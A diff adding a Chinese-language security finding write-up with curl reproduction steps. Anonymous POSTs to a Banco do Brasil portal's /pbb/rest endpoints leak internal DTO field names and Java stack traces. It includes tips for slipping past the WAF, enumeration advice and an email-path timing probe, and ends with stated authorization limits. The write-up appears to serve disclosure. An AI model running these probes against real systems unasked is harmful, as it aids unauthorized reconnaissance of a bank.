@@ -1,0 +1,139 @@
+# BB 门户 /pbb/rest 匿名表单端点信息泄露（Jackson DTO 字段清单 + Java 全栈）
+
+## 0. 结论摘要
+
+| 端点 | 触发方式 | 回显 |
+|---|---|---|
+| POST /pbb/rest/WsFormularioPadrao/{dirPai}/{dirFilho}/{seguimento}/{idioma}/{tempoCache}/{localizacao} | JSON 体含未定义字段 | 400 / text/plain / `Unrecognized field ... (class br.com.bb.rest.vo.DadosEnvioFormPadraoVO) ... (22 known properties: ...)` |
+| POST /pbb/rest/WsFormularioNewsletter/{dirFilho}/{tempoCache} | 空 JSON 体 | 500 / application/json / stackTrace[] 含 WsFormularioNewsletter#enviaEmail、#newsBB + portal 过滤器链 + Jersey 2.22.4 / WebLogic 帧 |
+
+两者均**无需认证/无需 Cookie**，且请求体被真实消费（三分支行为可区分）。
+
+## 1. 前置条件
+
+- 目标 `https://<TARGET_HOST>` 443 可达，形态为 `/pbb/rest/<Ws服务>/...`（Java + Jersey + WebLogic）。
+- 零账号、零 Cookie、零 Token。
+- 必须 `Content-Type: application/json`（Newsletter 的时序旁证可用 form 体）。
+- 本机挂代理/fake-ip → `curl --noproxy '*'`（否则代理页造出假 200/假 400）。
+- **串行、间隔 ≥14s**：前置 WAF/回源策略会拦截连发；这是本类最主要的假阴性来源。
+
+## 2. 复现步骤
+
+### 2.1 拿内部 DTO 类名与 22 个字段名
+
+```bash
+T=https://<TARGET_HOST>
+curl -sk --noproxy '*' -D h1.txt -o b1.txt -X POST \
+  -H 'Content-Type: application/json' \
+  -H 'Accept: application/json, text/plain, */*' \
+  --data '{"foo":"bar"}' \
+  "$T/pbb/rest/WsFormularioPadrao/<dirPai>/<dirFilho>/<seguimento>/<idioma>/<tempoCache>/<localizacao>"
+
+head -1 h1.txt; grep -o 'class [a-zA-Z0-9_.]*' b1.txt; grep -o '([0-9]* known properties[^)]*)' b1.txt
+```
+
+期望回显（原文骨架）：
+
+```
+HTTP/1.1 400 Bad Request
+Content-Type: text/plain
+
+Unrecognized field "foo" (class br.com.bb.rest.vo.DadosEnvioFormPadraoVO),
+not marked as ignorable (22 known properties: "campo100", "rotuloCampo100",
+"emailFrom", "rotuloCampo94", "campo94", ... , "tipoCampo100"))
+at [Source: REDACTED ...] (through reference chain:
+br.com.bb.rest.vo.DadosEnvioFormPadraoVO["foo"])
+```
+
+字段族的命名规律（可直接用于后续构造）：
+`campo94..campo100`、`tipoCampo94..tipoCampo100`、`rotuloCampo94..rotuloCampo100`、`emailFrom`。
+
+### 2.2 三分支对照（证明 body 真被解析）
+
+```bash
+URL="$T/pbb/rest/WsFormularioPadrao/<dirPai>/<dirFilho>/<seguimento>/<idioma>/<tempoCache>/<localizacao>"
+for body in '{}' '{"foo":"bar"}'; do
+  curl -sk --noproxy '*' -o /dev/null -w "%{http_code} %{size_download}  <- $body\n" \
+    -X POST -H 'Content-Type: application/json' --data "$body" "$URL"
+  sleep 14
+done
+curl -sk --noproxy '*' -o /dev/null -w "%{http_code} %{size_download}  <- empty body\n" \
+  -X POST -H 'Content-Type: application/json' --data '' "$URL"
+```
+
+判据：
+
+| body | 期望 |
+|---|---|
+| `{}` | 200 / 0B |
+| `{"foo":"bar"}` | 400 / ~613B（Jackson 原文） |
+| 0 字节 | 500 / ~61042B（通用错误页） |
+
+三者可区分 → 端点真实做 Jackson 绑定；三者一致 → 基本是前置拦截页，换出口/降速重试。
+
+### 2.3 匿名取完整 Java 栈
+
+```bash
+curl -sk --noproxy '*' -D h2.txt -o b2.txt -X POST \
+  -H 'Content-Type: application/json' \
+  -H 'Accept: application/json, text/plain, */*' \
+  --data '' "$T/pbb/rest/WsFormularioNewsletter/<dirFilho>/<tempoCache>"
+
+head -1 h2.txt
+python3 - <<'PY'
+import json
+d=json.load(open('b2.txt'))
+print(d.get('message'))
+for f in d.get('stackTrace',[]):
+    print(f.get('className'), f.get('methodName'), f.get('fileName'), f.get('lineNumber'))
+PY
+```
+
+期望看到（节选）：
+
+```
+HTTP/1.1 500 Internal Server Error
+Content-Type: application/json
+
+{"cause":null,
+ "stackTrace":[
+  {"methodName":"enviaEmail","fileName":"WsFormularioNewsletter.java","lineNumber":119,
+   "className":"br.com.bb.rest.componentes.WsFormularioNewsletter"},
+  {"methodName":"newsBB","fileName":"WsFormularioNewsletter.java","lineNumber":89, ...},
+  {"methodName":"doFilter","fileName":"FilterInterpretadorURL.java","lineNumber":93,
+   "className":"br.com.bb.portal.servlet.FilterInterpretadorURL"},
+  ... Jersey 2.22.4 / WebLogic 调度帧 ...],
+ "message":"Ocorreu uma indisponibilidade com nossa conexão..."}
+```
+
+同时核对响应头：`X-ORACLE-DMS-RID` / `X-ORACLE-ECID` / `Set-Cookie: TS...` 出现 → 说明是 WLS 应用直答，不是 Cloudflare 边缘自造页面。
+
+### 2.4 下游邮件发送路径是否被真实进入（时序旁证，可选）
+
+```bash
+time curl -sk --noproxy '*' -o b3.txt -w '%{http_code} %{size_download}\n' -X POST \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data 'email=<marker>%40example.invalid&nome=<marker>' \
+  "$T/pbb/rest/WsFormularioNewsletter/<dirFilho>/<tempoCache>"
+```
+
+现象：响应体与空体 500 同大小同 md5（~10408B），但耗时从 ~0.5s 升到 ~10.6s（~10x）。
+**只能作为"进入了发送路径"的旁证；固定失败、无可核验外发证据，禁止表述为"可匿名发信"。**
+
+## 3. 判据汇总
+
+- 命中 = 400 且正文含 `(class br.com.bb.rest.vo.<Xxx>VO)` 与 `(N known properties: ...)`；或 500 JSON 且 `stackTrace[]` 含 `br.com.bb.*` 类名 + 行号。
+- 响应头出现 `X-ORACLE-DMS-RID/ECID` → 应用直答；仅 Cloudflare 头 + HTML → 边缘页，不算命中。
+- 泄露价值：后端包结构（`br.com.bb.rest.vo/.componentes/.portal.servlet`）、请求模型全字段名、过滤器链顺序与类名，可用于定向字段构造与过滤器行为推断。
+
+## 4. 常见失败原因
+
+1. 走了代理 / fake-ip → 假 200 / 假 400。解决：`--noproxy '*'`。
+2. 连发过快 → 403/连接重置/边缘页。解决：单线程 ≥14s。
+3. Content-Type 不是 `application/json` → 不进 Jackson 绑定路径，拿不到 `known properties`。
+4. 路径段写错 → 落 500/61042B 通用页（与 0 字节体同形），容易被误判为"端点不存在"。先用已知可用的段值（seguimento=1、idioma=1、tempoCache=3600、dirPai=dirFilho、localizacao=数字站点ID）建立基线，再逐段变值枚举同族其它表单。
+5. 期望"漏洞利用"却只有测绘面：本类端点不回业务数据，价值在字段模型与栈；不要据此做批量表单提交或邮件轰炸。
+
+## 5. 合规边界
+
+只发只读请求与假数据（`example.invalid` 域邮箱、随机标记串）；不复用发现的栈信息去尝试 RCE/反序列化，除非另有明确授权。
